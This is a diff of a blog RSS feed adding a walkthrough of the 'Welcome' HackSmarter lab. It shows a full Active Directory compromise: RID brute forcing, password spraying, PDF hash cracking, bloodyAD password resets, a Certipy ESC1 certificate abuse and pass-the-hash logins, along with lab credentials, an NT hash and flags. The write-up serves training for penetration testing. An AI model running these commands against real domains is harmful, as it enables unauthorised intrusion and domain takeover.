@@ -6,8 +6,275 @@
     <description>Recent content in Active-Directory on Null Blog</description>
     <generator>Hugo</generator>
     <language>en</language>
-    <lastBuildDate>Thu, 03 Dec 2026 00:00:00 +0000</lastBuildDate>
+    <lastBuildDate>Tue, 08 Dec 2026 00:00:00 +0000</lastBuildDate>
     <atom:link href="https://nvru.github.io/tags/active-directory/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>Welcome - Walkthrough</title>
+      <link>https://nvru.github.io/walkthrough/hsm/welcome/</link>
+      <pubDate>Tue, 08 Dec 2026 00:00:00 +0000</pubDate>
+      <guid>https://nvru.github.io/walkthrough/hsm/welcome/</guid>
+      <description>Walkthrough for the Welcome lab (Easy Windows / Active Directory).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>OS:</strong> Windows Server / Active Directory</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>Attacker IP:</strong> <code>10.200.136.67</code></li>
+<li><strong>Target Machine:</strong> <code>10.1.67.66</code></li>
+<li><strong>Hostname:</strong> <code>DC01.WELCOME.local</code></li>
+<li><strong>Domain:</strong> <code>WELCOME.local</code></li>
+<li><strong>Initial Credentials:</strong> <code>e.hills:Il0vemyj0b2025!</code></li>
+</ul>
+<p>You are a member of the Hack Smarter Red Team. During a phishing engagement, credentials for the client&rsquo;s Active Directory environment were recovered. The objective was to enumerate the environment, elevate privileges, and demonstrate impact.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.1.67.66 -b <span style="color:#ae81ff">500</span> -- -Pn -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE       VERSION
+</span></span><span style="display:flex;"><span>53/tcp    open  domain        Simple DNS Plus
+</span></span><span style="display:flex;"><span>88/tcp    open  kerberos-sec  Microsoft Windows Kerberos
+</span></span><span style="display:flex;"><span>135/tcp   open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+</span></span><span style="display:flex;"><span>389/tcp   open  ldap          Microsoft Windows Active Directory LDAP (Domain: WELCOME.local)
+</span></span><span style="display:flex;"><span>445/tcp   open  microsoft-ds?
+</span></span><span style="display:flex;"><span>464/tcp   open  kpasswd5?
+</span></span><span style="display:flex;"><span>593/tcp   open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+</span></span><span style="display:flex;"><span>636/tcp   open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: WELCOME.local)
+</span></span><span style="display:flex;"><span>3268/tcp  open  ldap          Active Directory Global Catalog
+</span></span><span style="display:flex;"><span>3269/tcp  open  ssl/ldap      Active Directory Global Catalog SSL
+</span></span><span style="display:flex;"><span>3389/tcp  open  ms-wbt-server Microsoft Terminal Services
+</span></span><span style="display:flex;"><span>5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+</span></span><span style="display:flex;"><span>9389/tcp  open  mc-nmf        .NET Message Framing
+</span></span><span style="display:flex;"><span>49664/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>...
+</span></span><span style="display:flex;"><span>Service Info: Host: DC01; OS: Windows; CPE: cpe:/o:microsoft:windows
+</span></span></code></pre></div><p>The scan identified a Windows Domain Controller:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Notes</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>53</td>
+					<td>DNS</td>
+					<td>Simple DNS Plus</td>
+			</tr>
+			<tr>
+					<td>88</td>
+					<td>Kerberos</td>
+					<td>Domain authentication</td>
+			</tr>
+			<tr>
+					<td>389/636</td>
+					<td>LDAP/LDAPS</td>
+					<td><code>WELCOME.local</code></td>
+			</tr>
+			<tr>
+					<td>445</td>
+					<td>SMB</td>
+					<td>Signing enabled and required</td>
+			</tr>
+			<tr>
+					<td>3389</td>
+					<td>RDP</td>
+					<td><code>DC01.WELCOME.local</code></td>
+			</tr>
+			<tr>
+					<td>5985</td>
+					<td>WinRM</td>
+					<td>HTTPAPI 2.0</td>
+			</tr>
+			<tr>
+					<td>9389</td>
+					<td>ADWS</td>
+					<td>.NET Message Framing</td>
+			</tr>
+	</tbody>
+</table>
+<p>The certificate also revealed <code>WELCOME-CA</code>, indicating AD CS was deployed.</p>
+<p>I generated a hosts entry with NetExec.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.67.66 --generate-hosts-file /etc/hosts
+</span></span></code></pre></div><p><img alt="Generate hosts file" loading="lazy" src="/images/hsm/welcome/01.png"></p>
+<hr>
+<h2 id="smb-enumeration">SMB Enumeration</h2>
+<p>I validated the phishing credentials against SMB.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.67.66 -u <span style="color:#e6db74">&#39;e.hills&#39;</span> -p <span style="color:#e6db74">&#39;Il0vemyj0b2025!&#39;</span> --shares
+</span></span></code></pre></div><p>The credentials were valid, and <code>e.hills</code> had read access to the <code>Human Resources</code> share.</p>
+<p><img alt="SMB shares" loading="lazy" src="/images/hsm/welcome/02.png"></p>
+<p>Since <code>IPC$</code> was also readable, I performed RID brute forcing to enumerate domain users.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.67.66 -u <span style="color:#e6db74">&#39;e.hills&#39;</span> -p <span style="color:#e6db74">&#39;Il0vemyj0b2025!&#39;</span> --rid-brute
+</span></span></code></pre></div><p><img alt="RID brute force" loading="lazy" src="/images/hsm/welcome/03.png"></p>
+<p><img alt="RID brute force continued" loading="lazy" src="/images/hsm/welcome/04.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HR
+</span></span><span style="display:flex;"><span>e.hills
+</span></span><span style="display:flex;"><span>j.crickets
+</span></span><span style="display:flex;"><span>e.blanch
+</span></span><span style="display:flex;"><span>i.park
+</span></span><span style="display:flex;"><span>j.johnson
+</span></span><span style="display:flex;"><span>a.harris
+</span></span><span style="display:flex;"><span>IT
+</span></span><span style="display:flex;"><span>svc_ca
+</span></span><span style="display:flex;"><span>svc_web
+</span></span></code></pre></div><p>I tried password spraying the starting password across the discovered users, but it only worked for <code>e.hills</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.67.66 -u creds/users -p <span style="color:#e6db74">&#39;Il0vemyj0b2025!&#39;</span> --continue-on-success
+</span></span></code></pre></div><p><img alt="Password spray failed" loading="lazy" src="/images/hsm/welcome/05.png"></p>
+<hr>
+<h2 id="human-resources-share">Human Resources Share</h2>
+<p>I connected to the share as <code>e.hills</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient <span style="color:#e6db74">&#34;//10.1.67.66/Human Resources&#34;</span> -U <span style="color:#e6db74">&#39;WELCOME\e.hills&#39;</span>
+</span></span></code></pre></div><p>The share contained PDF files.</p>
+<p><img alt="HR share contents" loading="lazy" src="/images/hsm/welcome/06.png"></p>
+<p>I downloaded all of them.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mget *
+</span></span></code></pre></div><p><img alt="Downloaded files" loading="lazy" src="/images/hsm/welcome/07.png"></p>
+<p>Running <code>exiftool</code> on the files revealed author names.</p>
+<p><img alt="exiftool authors" loading="lazy" src="/images/hsm/welcome/08.png"></p>
+<p>The <code>Welcome Start Guide.pdf</code> was password-protected.</p>
+<p><img alt="Protected PDF" loading="lazy" src="/images/hsm/welcome/09.png"></p>
+<p>I converted it to a crackable hash with <code>pdf2john</code> and cracked it with John.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pdf2john <span style="color:#e6db74">&#39;Welcome Start Guide.pdf&#39;</span> &gt; wsg.hash
+</span></span><span style="display:flex;"><span>john wsg.hash --wordlist<span style="color:#f92672">=</span>/usr/share/seclists/Passwords/Leaked-Databases/rockyou-75.txt
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>humanresources
+</span></span></code></pre></div><p>Inside the PDF was a default password.</p>
+<p><img alt="Default password in PDF" loading="lazy" src="/images/hsm/welcome/10.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Welcome2025!@
+</span></span></code></pre></div><hr>
+<h2 id="password-spray">Password Spray</h2>
+<p>I sprayed the discovered default password across the user list.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.67.66 -u creds/users -p <span style="color:#e6db74">&#39;Welcome2025!@&#39;</span> --continue-on-success
+</span></span></code></pre></div><p>It was valid for <code>a.harris</code>.</p>
+<p><img alt="Password spray hit" loading="lazy" src="/images/hsm/welcome/11.png"></p>
+<p>I authenticated over WinRM as <code>a.harris</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i 10.1.67.66 -u a.harris -p <span style="color:#e6db74">&#39;Welcome2025!@&#39;</span>
+</span></span></code></pre></div><p><img alt="WinRM as a.harris" loading="lazy" src="/images/hsm/welcome/12.png"></p>
+<p>The user flag was on <code>a.harris</code>&rsquo;s desktop.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>type C:\Users\a.harris\desktop\user.txt
+</span></span></code></pre></div><p><img alt="User flag" loading="lazy" src="/images/hsm/welcome/13.png"></p>
+<hr>
+<h2 id="bloodhound">BloodHound</h2>
+<p>With valid credentials, I collected BloodHound data.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodhound-ce-python -d WELCOME.local -dc DC01.WELCOME.local -ns 10.1.67.66 --zip -c ALL -u e.hills -p <span style="color:#e6db74">&#39;Il0vemyj0b2025!&#39;</span>
+</span></span></code></pre></div><p><img alt="BloodHound collection" loading="lazy" src="/images/hsm/welcome/14.png"></p>
+<p><code>e.hills</code> did not have useful outbound permissions.</p>
+<p><img alt="e.hills permissions" loading="lazy" src="/images/hsm/welcome/15.png"></p>
+<p>BloodHound showed that <code>i.park</code> (Helpdesk group) could force-change passwords for <code>svc_ca</code> and <code>svc_web</code>.</p>
+<p><img alt="i.park ForceChangePassword" loading="lazy" src="/images/hsm/welcome/16.png"></p>
+<p>It also showed that <code>j.johnson</code> and <code>a.harris</code> had <code>GenericAll</code> over <code>i.park</code> through HR group membership.</p>
+<p><img alt="GenericAll over i.park" loading="lazy" src="/images/hsm/welcome/17.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="aharris---ipark">a.harris -&gt; i.park</h3>
+<p>Since <code>a.harris</code> had control over <code>i.park</code>, I reset <code>i.park</code>&rsquo;s password with BloodyAD.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodyAD --host <span style="color:#e6db74">&#39;10.1.67.66&#39;</span> -d <span style="color:#e6db74">&#39;WELCOME.local&#39;</span> -u <span style="color:#e6db74">&#39;a.harris&#39;</span> -p <span style="color:#e6db74">&#39;Welcome2025!@&#39;</span> set password <span style="color:#e6db74">&#39;i.park&#39;</span> <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="Reset i.park password" loading="lazy" src="/images/hsm/welcome/18.png"></p>
+<h3 id="ipark---svc_ca">i.park -&gt; svc_ca</h3>
+<p>As a member of Helpdesk, <code>i.park</code> could reset <code>svc_ca</code>&rsquo;s password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodyAD --host <span style="color:#e6db74">&#39;10.1.67.66&#39;</span> -d <span style="color:#e6db74">&#39;WELCOME.local&#39;</span> -u <span style="color:#e6db74">&#39;i.park&#39;</span> -p <span style="color:#e6db74">&#39;Password123!&#39;</span> set password <span style="color:#e6db74">&#39;svc_ca&#39;</span> <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="Reset svc_ca password" loading="lazy" src="/images/hsm/welcome/19.png"></p>
+<h3 id="svc_ca---administrator-esc1">svc_ca -&gt; Administrator (ESC1)</h3>
+<p>I enumerated AD CS with Certipy using the <code>svc_ca</code> account.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy find -u svc_ca@WELCOME.local -p <span style="color:#e6db74">&#39;Password123!&#39;</span> -dc-ip 10.1.67.66 -vulnerable
+</span></span></code></pre></div><p><img alt="Certipy find" loading="lazy" src="/images/hsm/welcome/20.png"></p>
+<p>Certipy reported vulnerable templates, including <strong>ESC1</strong>.</p>
+<p><img alt="ESC1 vulnerable template" loading="lazy" src="/images/hsm/welcome/21.png"></p>
+<p>I requested a certificate impersonating the domain Administrator.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy req -u <span style="color:#e6db74">&#39;svc_ca@welcome.local&#39;</span> -p <span style="color:#e6db74">&#39;Password123!&#39;</span> -dc-ip <span style="color:#e6db74">&#39;10.1.67.66&#39;</span> -target <span style="color:#e6db74">&#39;DC01.WELCOME.local&#39;</span> -ca <span style="color:#e6db74">&#39;WELCOME-CA&#39;</span> -template <span style="color:#e6db74">&#39;ESC1&#39;</span> -upn <span style="color:#e6db74">&#39;administrator@welcome.local&#39;</span>
+</span></span></code></pre></div><p><img alt="Certificate issued" loading="lazy" src="/images/hsm/welcome/22.png"></p>
+<p>I authenticated with the issued PFX to retrieve the Administrator NT hash.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy auth -pfx administrator.pfx -dc-ip 10.1.67.66
+</span></span></code></pre></div><p><img alt="Certipy auth" loading="lazy" src="/images/hsm/welcome/23.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>aad3b435b51404eeaad3b435b51404ee:0cf1b799460a39c852068b7c0574677a
+</span></span></code></pre></div><p>I authenticated over WinRM as Administrator.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i 10.1.67.66 -u administrator -H <span style="color:#e6db74">&#39;0cf1b799460a39c852068b7c0574677a&#39;</span>
+</span></span></code></pre></div><p><img alt="WinRM as Administrator" loading="lazy" src="/images/hsm/welcome/24.png"></p>
+<p>The root flag was on the Administrator desktop.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>type C:\Users\Administrator\desktop\root.txt
+</span></span></code></pre></div><p><img alt="Root flag" loading="lazy" src="/images/hsm/welcome/25.png"></p>
+<blockquote>
+<p><strong>Note:</strong> If Evil-WinRM is unstable on this target, <code>wmiexec2</code> can be used as an alternative:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pipx install git+https://github.com/ice-wzl/wmiexec2
+</span></span><span style="display:flex;"><span>wmiexec.py WELCOME.local/Administrator@10.1.67.66 -hashes :0cf1b799460a39c852068b7c0574677a -no-pass -debug
+</span></span></code></pre></div></blockquote>
+<hr>
+<h2 id="tools">Tools</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pipx install netexec evil-winrm-py bloodhound-ce certipy-ad bloodyAD
+</span></span></code></pre></div><table>
+	<thead>
+			<tr>
+					<th>Tool</th>
+					<th>Install / Reference</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>rustscan</code></td>
+					<td><code>cargo install rustscan</code></td>
+			</tr>
+			<tr>
+					<td><code>nmap</code></td>
+					<td><a href="https://github.com/nmap/nmap">https://github.com/nmap/nmap</a></td>
+			</tr>
+			<tr>
+					<td><code>nxc</code> (NetExec)</td>
+					<td><code>pipx install netexec</code></td>
+			</tr>
+			<tr>
+					<td><code>smbclient</code></td>
+					<td>System package (Samba); <code>man smbclient</code></td>
+			</tr>
+			<tr>
+					<td><code>exiftool</code></td>
+					<td>System package; <code>man exiftool</code></td>
+			</tr>
+			<tr>
+					<td><code>pdf2john</code> / <code>john</code></td>
+					<td><a href="https://github.com/openwall/john">https://github.com/openwall/john</a></td>
+			</tr>
+			<tr>
+					<td><code>bloodhound-ce-python</code></td>
+					<td><code>pipx install bloodhound-ce</code></td>
+			</tr>
+			<tr>
+					<td><code>bloodyAD</code></td>
+					<td><code>pipx install bloodyAD</code></td>
+			</tr>
+			<tr>
+					<td><code>certipy-ad</code></td>
+					<td><code>pipx install certipy-ad</code></td>
+			</tr>
+			<tr>
+					<td><code>evil-winrm-py</code></td>
+					<td><code>pipx install evil-winrm-py</code></td>
+			</tr>
+			<tr>
+					<td><code>wmiexec2</code></td>
+					<td><code>pipx install git+https://github.com/ice-wzl/wmiexec2</code></td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>e.hills:Il0vemyj0b2025!                           # initial (phishing)
+</span></span><span style="display:flex;"><span>humanresources                                    # Welcome Start Guide.pdf password
+</span></span><span style="display:flex;"><span>Welcome2025!@                                      # default password from PDF
+</span></span><span style="display:flex;"><span>a.harris:Welcome2025!@                             # WinRM
+</span></span><span style="display:flex;"><span>i.park:Password123!                                # reset by a.harris
+</span></span><span style="display:flex;"><span>svc_ca:Password123!                                # reset by i.park
+</span></span><span style="display:flex;"><span>administrator:0cf1b799460a39c852068b7c0574677a     # NT hash (ESC1)
+</span></span></code></pre></div><h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:46fa545e76f2b279ca97bd2c7f39ba12
+</span></span><span style="display:flex;"><span>root:7fbb500e363e81691681f6880ed38631
+</span></span></code></pre></div><hr>
+<h2 id="summary">Summary</h2>
+<p>Phishing-provided domain credentials gave SMB access to a Human Resources share containing a password-protected onboarding PDF. Cracking the PDF exposed a default password that was still valid for another user, providing WinRM access. BloodHound revealed a short delegation chain: <code>a.harris</code> could control <code>i.park</code>, <code>i.park</code> could reset <code>svc_ca</code>, and <code>svc_ca</code> could abuse an AD CS ESC1 template. Requesting a certificate as Administrator yielded the Domain Admin hash and full domain compromise.</p>
+]]></content:encoded>
+    </item>
     <item>
       <title>Arasaka - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/arasaka/</link>
